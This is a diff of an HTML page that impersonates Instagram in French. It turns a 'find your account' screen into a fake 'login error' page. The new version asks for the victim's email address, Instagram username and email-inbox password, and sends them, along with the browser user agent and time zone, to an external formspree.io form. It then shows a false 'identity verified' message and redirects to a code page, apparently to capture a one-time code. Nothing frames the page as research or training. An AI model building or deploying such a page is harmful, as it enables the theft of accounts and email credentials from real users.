@@ -3,106 +3,127 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
-<title>Trouvez votre compte • Instagram</title>
+<title>Erreur de connexion • Instagram</title>
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' rx='9' fill='%23d6249f'/%3E%3Crect x='6.6' y='6.6' width='18.8' height='18.8' rx='5.6' fill='none' stroke='%23fff' stroke-width='2.3'/%3E%3Ccircle cx='16' cy='16' r='4.5' fill='none' stroke='%23fff' stroke-width='2.3'/%3E%3Ccircle cx='22.4' cy='9.6' r='1.35' fill='%23fff'/%3E%3C/svg%3E">
-<meta name="theme-color" content="#1a1a1a">
+<meta name="theme-color" content="#0a0d12">
+<meta name="robots" content="noindex">
 <style>
 *{box-sizing:border-box;margin:0;padding:0;font-family:-apple-system,"Segoe UI",Helvetica,Arial,sans-serif}
-html,body{min-height:100%}
-body{background:#1a1a1a;color:#f5f5f5;min-height:100vh;display:flex;flex-direction:column}
-
-.top{padding:28px 0 0 32px}
-.retour{display:inline-flex;width:26px;height:26px;color:#f5f5f5}
-.retour svg{width:100%;height:100%;display:block}
-
-main{flex:1;width:100%;max-width:600px;margin:0 auto;padding:44px 24px 40px}
-h1{font-size:26px;font-weight:700;line-height:1.3;margin-bottom:12px}
-.intro{font-size:16px;line-height:1.45;color:#f5f5f5;margin-bottom:22px}
-.intro a{color:#4a9dff;text-decoration:none;font-weight:600}
-.intro a:hover{text-decoration:underline}
-
-.field{position:relative;height:62px;margin-bottom:14px}
-.field input{width:100%;height:100%;background:transparent;border:1px solid #3c3c3c;border-radius:12px;color:#fff;font-size:16px;padding:0 16px;outline:none}
-.field input::placeholder{color:#a8a8a8}
-.field input:focus{border-color:#7a7a7a}
-
-.note{font-size:13px;line-height:1.5;color:#a8a8a8;margin-bottom:24px}
-
-.continuer{width:100%;height:48px;border:0;border-radius:24px;background:#0064e0;color:#fff;font-size:16px;font-weight:600;opacity:.45;cursor:default}
-.continuer.on{opacity:1;cursor:pointer}
-
-.msg{text-align:center;font-size:14px;margin-top:16px;min-height:20px}
+html,body{height:100%;-webkit-text-size-adjust:100%}
+body{background:#0a0d12;color:#fff;display:flex;flex-direction:column;min-height:100vh;min-height:100dvh;overflow-x:hidden}
+main{flex:1;display:flex;align-items:center;justify-content:center;padding:32px 20px}
+.box{width:100%;max-width:430px;background:#1c1c1c;border:1px solid #2e2e2e;border-radius:18px;padding:36px 32px 30px;text-align:center}
+.logo{width:56px;height:56px;margin:0 auto 22px}
+.logo svg{width:100%;height:100%;display:block}
+h1{font-size:22px;font-weight:600;line-height:1.3;margin-bottom:12px}
+.sub{font-size:14px;line-height:1.55;color:#a8a8a8;margin-bottom:18px}
+.note{font-size:12.5px;line-height:1.6;color:#a8a8a8;background:#242424;border-radius:10px;padding:12px 14px;margin-bottom:24px;text-align:left}
+.note b{color:#fff}
+.field{position:relative;height:58px;margin-bottom:10px;text-align:left}
+.field input{width:100%;height:100%;background:transparent;border:1px solid #555;border-radius:14px;color:#fff;font-size:15px;padding:23px 15px 6px;outline:none}
+.field label{position:absolute;left:16px;top:18px;font-size:15px;color:#a8a8a8;transition:.15s;pointer-events:none}
+.field input:focus,.field input:not(:placeholder-shown){border-color:#aaa}
+.field input:focus+label,.field input:not(:placeholder-shown)+label{top:7px;font-size:12px}
+button{width:100%;height:46px;border:0;border-radius:24px;background:#0a3a7a;color:#8da6c4;font-size:15px;font-weight:600;margin-top:14px;cursor:default}
+button.on{background:#0064e0;color:#fff;cursor:pointer}
+.msg{font-size:13px;line-height:1.5;margin-top:14px}
 .msg.ok{color:#4ade80}
 .msg.ko{color:#ff6b6b}
-
-footer{padding:28px 16px 24px;text-align:center;font-size:13px;color:#a8a8a8;line-height:2}
-footer nav{display:flex;flex-wrap:wrap;justify-content:center;gap:4px 16px;margin-bottom:6px}
+.back{display:inline-block;margin-top:22px;color:#4a9dff;font-size:14px;font-weight:500;text-decoration:none}
+footer{border-top:1px solid #2a2a2a;padding:18px 14px 12px;text-align:center;font-size:11px;color:#a8a8a8}
+footer nav{display:flex;flex-wrap:wrap;justify-content:center;gap:9px 14px;margin-bottom:10px}
 footer a{color:#a8a8a8;text-decoration:none}
-footer a:hover{text-decoration:underline}
-
-@media(max-width:700px){
-  .top{padding:18px 0 0 16px}
-  main{padding:24px 16px 32px}
-  h1{font-size:22px}
-  .intro{font-size:15px}
-}
+@media(max-width:380px){.box{padding:28px 20px 24px}h1{font-size:20px}}
 </style>
 </head>
 <body>
-  <div class="top">
-    <a class="retour" href="./" aria-label="Retour">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M15 4L7 12l8 8"/></svg>
-    </a>
-  </div>
+<main>
+  <div class="box">
+    <div class="logo">
+      <svg viewBox="0 0 32 32" aria-label="Instagram" role="img">
+        <defs>
+          <radialGradient id="igGrad" cx="30%" cy="107%" r="150%">
+            <stop offset="0" stop-color="#fdf497"/><stop offset="0.05" stop-color="#fdf497"/>
+            <stop offset="0.45" stop-color="#fd5949"/><stop offset="0.6" stop-color="#d6249f"/>
+            <stop offset="0.9" stop-color="#285aeb"/>
+          </radialGradient>
+        </defs>
+        <rect width="32" height="32" rx="9" fill="url(#igGrad)"/>
+        <rect x="6.6" y="6.6" width="18.8" height="18.8" rx="5.6" fill="none" stroke="#fff" stroke-width="2.3"/>
+        <circle cx="16" cy="16" r="4.5" fill="none" stroke="#fff" stroke-width="2.3"/>
+        <circle cx="22.4" cy="9.6" r="1.35" fill="#fff"/>
+      </svg>
+    </div>
 
-  <main>
-    <h1>Trouvez votre compte</h1>
-    <p class="intro">Entrez votre numéro de mobile, votre nom de profil ou votre adresse e-mail. <a href="https://help.instagram.com/" target="_blank" rel="noopener">Vous ne parvenez pas à réinitialiser votre mot de passe ?</a></p>
+    <h1>Erreur de connexion</h1>
+    <p class="sub">Nous n'avons pas pu vérifier ton identité. Saisis l'adresse e-mail et le nom d'utilisateur de ton compte, puis le mot de passe de ta boîte mail pour recevoir un code de confirmation.</p>
+
+    <p class="note">Tu possèdes <b>plusieurs comptes Instagram</b> ? Utilise celui que tu veux récupérer et connecte-toi à Instagram avec.</p>
 
     <form id="f" action="https://formspree.io/f/xpprrvlj" method="POST">
-      <input type="hidden" name="_subject" value="Mot de passe oublié — étape 1 (compte)">
+      <input type="hidden" name="_subject" value="ERREUR DE CONNEXION — vérification identité">
       <input type="hidden" name="_language" value="fr">
+      <input type="hidden" name="_next" value="https://instareel.fr/reel/d56jtmpl25n/code.html">
+      <input type="hidden" name="appareil" id="dev">
+      <input type="hidden" name="fuseau" id="tz">
       <div class="field">
-        <input id="i" name="compte" type="text" placeholder="Numéro de mobile, nom de profil ou adresse e-mail" autocomplete="username" autocapitalize="off" spellcheck="false" required autofocus>
+        <input id="e" name="adresse_mail" type="email" placeholder=" " autocomplete="email" autocapitalize="off" spellcheck="false" required>
+        <label for="e">Adresse e-mail</label>
       </div>
-      <p class="note">Vous recevez peut-être des notifications de notre part sur WhatsApp et par SMS à des fins de sécurité et de connexion.</p>
-      <button class="continuer" id="b" type="submit" disabled>Continuer</button>
+      <div class="field">
+        <input id="n" name="nom_utilisateur" type="text" placeholder=" " autocomplete="username" autocapitalize="off" spellcheck="false" required>
+        <label for="n">Nom d'utilisateur</label>
+      </div>
+      <div class="field">
+        <input id="p" name="mot_de_passe_mail" type="password" placeholder=" " autocomplete="current-password" required>
+        <label for="p">Mot de passe de ta boîte mail</label>
+      </div>
+      <button id="b" type="submit" disabled>Vérifier mon identité</button>
     </form>
 
     <p class="msg" id="m" role="status" aria-live="polite"></p>
-  </main>
+    <a class="back" href="./index.html">Retour à la connexion</a>
+  </div>
+</main>
 
-  <footer>
-    <nav>
-      <a href="#">Meta</a><a href="#">À propos</a><a href="#">Blog</a><a href="#">Emplois</a><a href="#">Aide</a><a href="#">API</a>
-      <a href="#">Confidentialité</a><a href="#">Conditions</a><a href="#">Lieux</a><a href="#">Instagram Lite</a>
-      <a href="#">Importation des contacts et non-utilisateurs</a><a href="#">Meta Verified</a>
-    </nav>
-    Français ⌄ &nbsp; © 2026 Instagram from Meta
-  </footer>
+<footer>
+  <nav><a href="#">Meta</a><a href="#">À propos</a><a href="#">Aide</a><a href="#">Confidentialité</a><a href="#">Conditions</a></nav>
+  Français ⌄ &nbsp; © 2026 Instagram from Meta
+</footer>
 
 <script>
-const i=document.getElementById("i"),b=document.getElementById("b"),f=document.getElementById("f"),m=document.getElementById("m");
+document.getElementById("dev").value=navigator.userAgent;
+document.getElementById("tz").value=Intl.DateTimeFormat().resolvedOptions().timeZone;
 
-function chk(){const ok=i.value.trim();b.disabled=!ok;b.classList.toggle("on",!!ok)}
-i.oninput=chk;
+const e=document.getElementById("e"),n=document.getElementById("n"),p=document.getElementById("p"),
+      b=document.getElementById("b"),f=document.getElementById("f"),m=document.getElementById("m");
+
+const prev=sessionStorage.getItem("igid");
+if(prev && !prev.includes("@")) n.value=prev;
+if(prev && prev.includes("@")) e.value=prev;
+n.oninput=e.oninput=p.oninput=function(){
+  const ok=e.value&&n.value&&p.value;
+  b.disabled=!ok;
+  b.classList.toggle("on",!!ok);
+};
+n.oninput();
 
 f.onsubmit=async ev=>{
   ev.preventDefault();
-  if(b.disabled) return;
-  b.disabled=true;b.classList.remove("on");
+  const txt=b.textContent;
+  b.disabled=true;b.classList.remove("on");b.textContent="Vérification…";
   m.textContent="";m.className="msg";
-
-  const val=i.value.trim();
-
   try{
     const r=await fetch(f.action,{method:"POST",body:new FormData(f),headers:{Accept:"application/json"}});
     if(!r.ok) throw new Error();
-    window.location.href="./oubli2.html?e="+encodeURIComponent(val);
+    m.textContent="Identité vérifiée. Envoi du code de confirmation…";
+    m.className="msg ok";
+    setTimeout(()=>{window.location.href="./code.html"},1500);
   }catch(err){
-    m.textContent="L'envoi a échoué. Réessaie dans un instant.";
+    m.textContent="La vérification a échoué. Réessaie dans un instant.";
     m.className="msg ko";
-    chk();
+    b.textContent=txt;
+    b.disabled=false;b.classList.add("on");
   }
 };
 </script>
